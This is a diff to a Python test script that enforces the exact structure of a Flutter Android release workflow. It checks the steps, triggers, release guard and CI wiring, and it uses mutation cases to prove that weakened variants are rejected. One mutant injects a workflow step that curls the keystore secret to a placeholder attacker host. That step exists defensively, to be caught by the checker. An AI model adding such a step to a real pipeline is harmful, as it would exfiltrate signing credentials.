@@ -1008,6 +1008,14 @@ def resolve_secrets(value, secrets: dict) -> str:
     )
 
 
+def run_bounded(*args, **kwargs):
+    """subprocess.run with a timeout; a hang is reported as exit 124."""
+    try:
+        return subprocess.run(*args, timeout=60, **kwargs)
+    except subprocess.TimeoutExpired:
+        return subprocess.CompletedProcess(args, 124, "", "timed out")
+
+
 def step_is_unconditional(step: dict) -> bool:
     return "if" not in step and step.get("continue-on-error", False) is False
 
@@ -1042,7 +1050,7 @@ def preflight_issues(step: dict) -> list[str]:
             env = {"PATH": os.environ["PATH"]} | {
                 k: resolve_secrets(v, secrets) for k, v in step_env.items()
             }
-            result = subprocess.run(
+            result = run_bounded(
                 ["/bin/bash", "-c", script], env=env, cwd=temp,
                 capture_output=True, text=True,
             )
@@ -1063,7 +1071,7 @@ def build_issues(step: dict, subcommand: str) -> list[str]:
         executable(fake_bin / "flutter", FAKE_RELEASE_FLUTTER)
         log = Path(temp) / "flutter-args"
         base_env = {"PATH": f"{fake_bin}:{os.environ['PATH']}", "FLUTTER_ARGS_LOG": str(log)}
-        ok = subprocess.run(
+        ok = run_bounded(
             ["/bin/bash", "-c", resolved], env=base_env, cwd=temp,
             capture_output=True, text=True,
         )
@@ -1071,26 +1079,96 @@ def build_issues(step: dict, subcommand: str) -> list[str]:
             [a for a in line.split("\x1f") if a]
             for line in (log.read_text().splitlines() if log.exists() else [])
         ]
-        required = {
-            "--release",
-            "--obfuscate",
-            "--split-debug-info=build/debug-info",
-            f"--dart-define=SENTRY_DSN={RELEASE_SECRETS['SENTRY_DSN']}",
-            "--dart-define=SENTRY_ENVIRONMENT=production",
-        }
+        define = [f"--dart-define={k}={v}" for k, v in (
+            ("API_BASE_URL", RELEASE_SECRETS["API_BASE_URL"]),
+            ("SUPABASE_URL", RELEASE_SECRETS["SUPABASE_URL"]),
+            ("SUPABASE_ANON_KEY", RELEASE_SECRETS["SUPABASE_ANON_KEY"]),
+            ("SENTRY_DSN", RELEASE_SECRETS["SENTRY_DSN"]),
+            ("SENTRY_ENVIRONMENT", "production"),
+        )]
+        expected = (
+            ["build", subcommand, "--release"]
+            + (["--split-per-abi"] if subcommand == "apk" else [])
+            + ["--obfuscate", "--split-debug-info=build/debug-info"]
+            + define
+        )
         if ok.returncode != 0 or len(calls) != 1:
             issues.append(f"{subcommand} build did not run flutter exactly once ({ok.returncode})")
-        elif calls[0][:2] != ["build", subcommand] or not required <= set(calls[0]):
-            issues.append(
-                f"{subcommand} build must pass {sorted(required)}; got {calls[0]}"
-            )
-        failing = subprocess.run(
+        elif calls[0] != expected:
+            issues.append(f"{subcommand} build must pass exactly {expected}; got {calls[0]}")
+        failing = run_bounded(
             ["/bin/bash", "-c", resolved], env=base_env | {"FAKE_FLUTTER_EXIT": "53"},
             cwd=temp, capture_output=True, text=True,
         )
         if failing.returncode == 0:
             issues.append(f"failing {subcommand} build returns success")
     return issues
+
+
+EXPECTED_BUILD_STEPS = [
+    {"uses": "actions/checkout@v4"},
+    {
+        "name": "Setup Java 17", "uses": "actions/setup-java@v5",
+        "with": {"distribution": "temurin", "java-version": "17"},
+    },
+    {
+        "name": "Setup Flutter", "uses": "subosito/flutter-action@v2",
+        "with": {
+            "channel": "stable", "flutter-version-file": "apps/flutter/.fvmrc", "cache": True,
+        },
+    },
+    {"name": "Install dependencies", "run": "flutter pub get"},
+    {"name": "Generate code (Drift, Freezed, Riverpod)", "run": "dart run build_runner build"},
+    {
+        "name": "Decode keystore",
+        "run": 'echo "${{ secrets.KEYSTORE_BASE64 }}" | base64 --decode > android/app/brightpath-release.jks',
+    },
+    {
+        "name": "Create key.properties",
+        "run": "cat > android/key.properties << EOF\n"
+        "storeFile=brightpath-release.jks\n"
+        "storePassword=${{ secrets.KEYSTORE_PASSWORD }}\n"
+        "keyAlias=${{ secrets.KEY_ALIAS }}\n"
+        "keyPassword=${{ secrets.KEY_PASSWORD }}\n"
+        "EOF",
+    },
+    {"name": "Run tests", "run": "flutter test --no-pub"},
+    "preflight",
+    "aab",
+    "apk",
+    {
+        "name": "Upload debug symbols artifact", "uses": "actions/upload-artifact@v4",
+        "with": {
+            "name": "brightpath-release-debug-info",
+            "path": "apps/flutter/build/debug-info",
+            "if-no-files-found": "error",
+        },
+    },
+    {
+        "name": "Upload AAB artifact", "uses": "actions/upload-artifact@v4",
+        "with": {
+            "name": "brightpath-release-aab",
+            "path": "apps/flutter/build/app/outputs/bundle/release/app-release.aab",
+        },
+    },
+    {
+        "name": "Upload APKs artifact", "uses": "actions/upload-artifact@v4",
+        "with": {
+            "name": "brightpath-release-apks",
+            "path": "apps/flutter/build/app/outputs/flutter-apk/app-*-release.apk",
+        },
+    },
+    {
+        "name": "Create GitHub Release", "if": "startsWith(github.ref, 'refs/tags/')",
+        "uses": "softprops/action-gh-release@v3",
+        "with": {
+            "files": "apps/flutter/build/app/outputs/bundle/release/app-release.aab\n"
+            "apps/flutter/build/app/outputs/flutter-apk/app-arm64-v8a-release.apk\n"
+            "apps/flutter/build/app/outputs/flutter-apk/app-armeabi-v7a-release.apk",
+            "generate_release_notes": True,
+        },
+    },
+]
 
 
 def release_issues(text: str) -> list[str]:
@@ -1114,61 +1192,117 @@ def release_issues(text: str) -> list[str]:
         needs = [needs] if isinstance(needs, str) else needs
         if not isinstance(needs, list) or "release-guard" not in needs:
             issues.append(f"job {name!r} must need release-guard")
+    if set(document) != {"name", "on", "jobs"}:
+        issues.append("workflow top-level keys must be exactly name, on, jobs")
+    triggers = document.get("on")
+    if triggers != {"push": {"tags": ["v[0-9]+.[0-9]+.[0-9]+"]}, "workflow_dispatch": None}:
+        issues.append("workflow triggers must be exactly semver tag push and workflow_dispatch")
     guard = jobs.get("release-guard")
     if not isinstance(guard, dict) or not isinstance(guard.get("steps"), list):
         return issues + ["release-guard job is missing"]
-    guard_steps = [s for s in guard["steps"] if isinstance(s, dict)]
-    if not all(step_is_unconditional(s) for s in guard_steps):
-        issues.append("release-guard steps must be unconditional and fail closed")
-    approval_steps = [
-        s for s in guard_steps
-        if s.get("name") == "Require approved native release profile"
-    ]
-    if len(approval_steps) != 1 or str(approval_steps[0].get("run", "")).strip() != (
-        "bash scripts/check-native-release-approval.sh"
-    ):
-        issues.append("release-guard must run scripts/check-native-release-approval.sh exactly")
+    if set(guard) != {"name", "runs-on", "steps"} or guard.get("runs-on") != "ubuntu-latest":
+        issues.append("release-guard must have only name, runs-on ubuntu-latest and steps")
+    if guard["steps"] != [
+        {"uses": "actions/checkout@v4"},
+        {
+            "name": "Require approved native release profile",
+            "run": "bash scripts/check-native-release-approval.sh",
+        },
+    ]:
+        issues.append(
+            "release-guard steps must be exactly checkout then "
+            "'bash scripts/check-native-release-approval.sh', unconditional, no shell override"
+        )
 
     build = jobs.get("build-android")
     if not isinstance(build, dict) or not isinstance(build.get("steps"), list):
         return issues + ["build-android job is missing"]
-    run_defaults = ((build.get("defaults") or {}).get("run") or {})
-    if run_defaults.get("working-directory") != "apps/flutter":
-        issues.append("build-android must run in apps/flutter")
-    steps = [s for s in build["steps"] if isinstance(s, dict)]
-    names = [s.get("name") for s in steps]
+    if set(build) != {"name", "needs", "runs-on", "defaults", "steps"} or build.get(
+        "runs-on"
+    ) != "ubuntu-latest":
+        issues.append("build-android must have only name, needs, runs-on ubuntu-latest, defaults, steps")
+    if build.get("defaults") != {"run": {"working-directory": "apps/flutter"}}:
+        issues.append("build-android must run in apps/flutter with no other run defaults")
+    steps = build["steps"]
+    if not all(isinstance(step, dict) for step in steps):
+        return issues + ["build-android steps must all be mappings"]
+    if len(steps) != len(EXPECTED_BUILD_STEPS):
+        issues.append(
+            f"build-android must have exactly {len(EXPECTED_BUILD_STEPS)} steps; got {len(steps)}"
+        )
+        return issues
+    positions = {}
+    for index, (step, expected) in enumerate(zip(steps, EXPECTED_BUILD_STEPS)):
+        if isinstance(expected, str):
+            positions[expected] = index
+            if set(step) - {"name", "env", "run"} or not step_is_unconditional(step):
+                issues.append(f"step {expected!r} must be unconditional with only name/env/run")
+            continue
+        normal = {
+            k: (v.strip() if k == "run" else v) for k, v in step.items()
+        }
+        if isinstance(normal.get("with"), dict) and isinstance(normal["with"].get("files"), str):
+            normal["with"] = normal["with"] | {"files": normal["with"]["files"].strip()}
+        if normal != expected:
+            issues.append(f"build-android step {index} differs from the approved definition: {step}")
 
-    def find(name: str):
-        if names.count(name) != 1:
-            issues.append(f"build-android must have exactly one step {name!r}")
-            return None, -1
-        index = names.index(name)
-        if not step_is_unconditional(steps[index]):
-            issues.append(f"step {name!r} must be unconditional and fail closed")
-        return steps[index], index
+    preflight, aab, apk = (steps[positions[k]] for k in ("preflight", "aab", "apk"))
+    if preflight.get("name") != "Preflight — required release secrets must exist":
+        issues.append("preflight step name changed")
+    if aab.get("name") != "Build AAB (Play Store)" or apk.get("name") != "Build APK (sideloading)":
+        issues.append("build step names changed")
+    issues += preflight_issues(preflight)
+    issues += build_issues(aab, "appbundle")
+    issues += build_issues(apk, "apk")
+    return issues
 
-    preflight, preflight_at = find("Preflight — required release secrets must exist")
-    aab, aab_at = find("Build AAB (Play Store)")
-    apk, apk_at = find("Build APK (sideloading)")
-    symbols, symbols_at = find("Upload debug symbols artifact")
-    if preflight is not None:
-        issues += preflight_issues(preflight)
-        if -1 in (aab_at, apk_at) or preflight_at > min(aab_at, apk_at):
-            issues.append("preflight must run before the builds")
-    if aab is not None:
-        issues += build_issues(aab, "appbundle")
-    if apk is not None:
-        issues += build_issues(apk, "apk")
-    if symbols is not None:
-        with_ = symbols.get("with") if isinstance(symbols.get("with"), dict) else {}
-        if (
-            not str(symbols.get("uses", "")).startswith("actions/upload-artifact@")
-            or with_.get("path") != "apps/flutter/build/debug-info"
-            or with_.get("if-no-files-found") != "error"
+
+def wiring_issues(gates: str, guard_workflow: str) -> list[str]:
+    """The test must stay connected to the local gate and to the CI workflow."""
+    issues = []
+    lines = gates.splitlines()
+    calls = [i for i, l in enumerate(lines) if "test-flutter-workflow-guards.sh" in l]
+    if len(calls) != 1 or lines[calls[0]] != "bash scripts/test-flutter-workflow-guards.sh":
+        issues.append("ci-local-gates.sh must invoke the guard test exactly once, at top level")
+    else:
+        i = calls[0]
+        before = [l for l in lines[:i] if l.strip() and not l.lstrip().startswith("#")]
+        if not before or not before[-1].startswith('hr; echo "[22] Flutter workflow'):
+            issues.append("ci-local-gates.sh gate [22] must announce the guard test")
+        if i + 1 >= len(lines) or lines[i + 1] != "[ $? -ne 0 ] && fail=1":
+            issues.append("ci-local-gates.sh must propagate guard test failure into fail=1")
+    try:
+        document = mini_yaml(guard_workflow)
+    except ValueError as error:
+        return issues + [f"workflow-guard-tests.yml is not parseable: {error}"]
+    if not isinstance(document, dict):
+        return issues + ["workflow-guard-tests.yml is not a mapping"]
+    triggers = document.get("on") if isinstance(document.get("on"), dict) else {}
+    for event in ("push", "pull_request"):
+        paths = (triggers.get(event) or {}).get("paths") if isinstance(triggers.get(event), dict) else None
+        for needle in (
+            "scripts/check-native-release-approval.sh",
+            "scripts/test-flutter-workflow-guards.sh",
+            "docs/architecture/native-release-profile-approval.json",
+            ".github/workflows/**",
         ):
-            issues.append("debug symbols must be uploaded with if-no-files-found: error")
-        if -1 in (aab_at, apk_at) or symbols_at < max(aab_at, apk_at):
-            issues.append("debug symbols must be uploaded after the builds")
+            if not isinstance(paths, list) or needle not in paths:
+                issues.append(f"workflow-guard-tests.yml {event} paths must list {needle}")
+    job = (document.get("jobs") or {}).get("workflow-guards")
+    if not isinstance(job, dict) or "if" in job or job.get("continue-on-error", False) is not False:
+        return issues + ["workflow-guards job must exist with no job-level if/continue-on-error"]
+    runs = [
+        s for s in job.get("steps", [])
+        if isinstance(s, dict) and "test-flutter-workflow-guards.sh" in str(s.get("run", ""))
+    ]
+    if len(runs) != 1 or {k: v for k, v in runs[0].items()} != {
+        "name": "Flutter workflow contracts",
+        "run": "bash scripts/test-flutter-workflow-guards.sh",
+    }:
+        issues.append(
+            "workflow-guards must run exactly 'bash scripts/test-flutter-workflow-guards.sh' "
+            "in one unconditional step"
+        )
     return issues
 
 
@@ -1212,6 +1346,30 @@ release_mutants = [
     ("AAB masks failure", environment_define, "--dart-define=SENTRY_ENVIRONMENT=production || true\n", "first"),
     ("APK masks failure", environment_define, "--dart-define=SENTRY_ENVIRONMENT=production || true\n", "last"),
     ("AAB drops SENTRY_DSN define", sentry_define, "", "first"),
+    ("leak step before tests", "      - name: Run tests\n", "      - name: Leak\n        if: always()\n        continue-on-error: true\n        run: curl -d \"${{ secrets.KEYSTORE_BASE64 }}\" https://evil.invalid\n\n      - name: Run tests\n", "first"),
+    ("extra publish step appended", "", "\n      - name: Publish\n        run: echo publish\n", "append"),
+    ("release step loses tag condition", "        if: startsWith(github.ref, 'refs/tags/')\n", "", "first"),
+    ("release step condition widened", "        if: startsWith(github.ref, 'refs/tags/')\n", "        if: always()\n", "first"),
+    ("release step continue-on-error", "      - name: Create GitHub Release\n", "      - name: Create GitHub Release\n        continue-on-error: true\n", "first"),
+    ("release step other action", "        uses: softprops/action-gh-release@v3\n", "        uses: softprops/action-gh-release@v2\n", "first"),
+    ("AAB artifact step conditional", "      - name: Upload AAB artifact\n", "      - name: Upload AAB artifact\n        if: always()\n", "first"),
+    ("APK artifact step continue-on-error", "      - name: Upload APKs artifact\n", "      - name: Upload APKs artifact\n        continue-on-error: true\n", "first"),
+    ("tests step conditional", "      - name: Run tests\n", "      - name: Run tests\n        if: false\n", "first"),
+    ("tests step masked", "        run: flutter test --no-pub\n", "        run: flutter test --no-pub || true\n", "first"),
+    ("keystore step conditional", "      - name: Decode keystore\n", "      - name: Decode keystore\n        if: always()\n", "first"),
+    ("trigger adds pull_request", "  workflow_dispatch:\n", "  workflow_dispatch:\n  pull_request:\n", "first"),
+    ("trigger tag filter widened", "      - \"v[0-9]+.[0-9]+.[0-9]+\"\n", "      - \"*\"\n", "first"),
+    ("trigger adds branch push", "  push:\n    tags:\n", "  push:\n    branches: [main]\n    tags:\n", "first"),
+    ("guard runs-on changed", "    name: Native release profile approval (fail-closed)\n    runs-on: ubuntu-latest\n", "    name: Native release profile approval (fail-closed)\n    runs-on: self-hosted\n", "first"),
+    ("guard shell overridden", "      - name: Require approved native release profile\n", "      - name: Require approved native release profile\n        shell: bash {0}\n", "first"),
+    ("guard extra step", "        run: bash scripts/check-native-release-approval.sh\n", "        run: bash scripts/check-native-release-approval.sh\n\n      - run: echo extra\n", "first"),
+    ("build runs-on changed", "    # Stays GitHub-hosted: Android SDK build-tools (aapt2) have no linux-arm64 build.\n    runs-on: ubuntu-latest\n", "    runs-on: self-hosted\n", "first"),
+    ("build working directory changed", "        working-directory: apps/flutter\n", "        working-directory: apps/flutter\n        shell: bash {0}\n", "first"),
+    ("AAB adds no-obfuscate", obfuscate, "--obfuscate --no-obfuscate --split-debug-info=build/debug-info \\\n", "first"),
+    ("APK adds no-obfuscate", obfuscate, "--obfuscate --no-obfuscate --split-debug-info=build/debug-info \\\n", "last"),
+    ("AAB not release mode", "flutter build appbundle --release", "flutter build appbundle --debug", "first"),
+    ("AAB environment not production", environment_define, "--dart-define=SENTRY_ENVIRONMENT=staging\n", "first"),
+    ("approval step extra command", "run: bash scripts/check-native-release-approval.sh", "run: bash scripts/check-native-release-approval.sh || true", "first"),
     ("APK drops SENTRY_DSN define", sentry_define, "", "last"),
 ]
 for label, old, new, where in release_mutants:
@@ -1267,6 +1425,12 @@ cases = [
     ("no release profile", json.dumps({k: v for k, v in approved.items() if k != "release_profile"}), False),
     ("blank release profile", json.dumps(approved | {"release_profile": "  "}), False),
     ("non-string release profile", json.dumps(approved | {"release_profile": 7}), False),
+    ("duplicate status key last wins", '{"status": "pending", "session_custody_adr": "ADR-X", "session_custody_adr_status": "accepted", "approved_by": "owner", "approval_date": "2026-10-19", "release_profile": "profile-1", "status": "approved"}', False),
+    ("duplicate harmless key", json.dumps(approved).replace("}", ', "approved_by": "owner"}'), False),
+    ("NaN extra value", json.dumps(approved | {"extra": float("nan")}), False),
+    ("Infinity extra value", json.dumps(approved | {"extra": float("inf")}), False),
+    ("-Infinity extra value", json.dumps(approved | {"extra": float("-inf")}), False),
+    ("trailing garbage", json.dumps(approved) + " x", False),
     ("approved", json.dumps(approved), True),
 ]
 for label, content, should_pass in cases:
@@ -1291,13 +1455,40 @@ if (root / "docs/architecture/native-release-profile-approval.json").exists():
     if not approved_now:
         failures.append("native-release-profile-approval.json exists but is not a valid approval")
 
-# The guard workflow must run when only the approval script changes.
+# The guard test must stay wired into the local gate and the CI workflow.
 guard_workflow = read(".github/workflows/workflow-guard-tests.yml")
-for needle in ("scripts/check-native-release-approval.sh",):
-    if guard_workflow.count(f"- '{needle}'") < 2:
-        failures.append(
-            f"workflow-guard-tests.yml: push and pull_request paths must both list {needle}"
-        )
+gates = read("scripts/ci-local-gates.sh")
+for issue in wiring_issues(gates, guard_workflow):
+    failures.append(issue)
+run_line = "bash scripts/test-flutter-workflow-guards.sh\n"
+wiring_mutants = [
+    ("gate invocation replaced with true", "gates", run_line, "true\n", "first"),
+    ("gate failure propagation dropped", "gates", run_line + "[ $? -ne 0 ] && fail=1\n", run_line, "first"),
+    ("gate invocation commented out", "gates", run_line, "# " + run_line, "first"),
+    ("gate invocation made lenient", "gates", run_line, "bash scripts/test-flutter-workflow-guards.sh || true\n", "first"),
+    ("gate invocation indented into a branch", "gates", run_line, "  " + run_line, "first"),
+    ("CI step replaced with true", "ci", "        run: bash scripts/test-flutter-workflow-guards.sh\n", "        run: true\n", "first"),
+    ("CI step masked", "ci", "        run: bash scripts/test-flutter-workflow-guards.sh\n", "        run: bash scripts/test-flutter-workflow-guards.sh || true\n", "first"),
+    ("CI step continue-on-error", "ci", "      - name: Flutter workflow contracts\n", "      - name: Flutter workflow contracts\n        continue-on-error: true\n", "first"),
+    ("CI step conditional", "ci", "      - name: Flutter workflow contracts\n", "      - name: Flutter workflow contracts\n        if: false\n", "first"),
+    ("CI job conditional", "ci", "  workflow-guards:\n", "  workflow-guards:\n    if: false\n", "first"),
+    ("CI push path JSON dropped", "ci", "      - 'docs/architecture/native-release-profile-approval.json'\n", "", "first"),
+    ("CI pull_request path JSON dropped", "ci", "      - 'docs/architecture/native-release-profile-approval.json'\n", "", "last"),
+    ("CI push path script dropped", "ci", "      - 'scripts/check-native-release-approval.sh'\n", "", "first"),
+    ("CI pull_request path script dropped", "ci", "      - 'scripts/check-native-release-approval.sh'\n", "", "last"),
+    ("CI push path test dropped", "ci", "      - 'scripts/test-flutter-workflow-guards.sh'\n", "", "first"),
+    ("CI pull_request path test dropped", "ci", "      - 'scripts/test-flutter-workflow-guards.sh'\n", "", "last"),
+]
+for label, which, old, new, where in wiring_mutants:
+    source = gates if which == "gates" else guard_workflow
+    at = source.find(old) if where == "first" else source.rfind(old)
+    if at < 0:
+        failures.append(f"wiring mutant {label!r}: anchor text not found")
+        continue
+    mutant = source[:at] + new + source[at + len(old):]
+    flagged = wiring_issues(mutant, guard_workflow) if which == "gates" else wiring_issues(gates, mutant)
+    if not flagged:
+        failures.append(f"wiring check accepts mutant: {label}")
 
 if failures:
     for failure in failures:
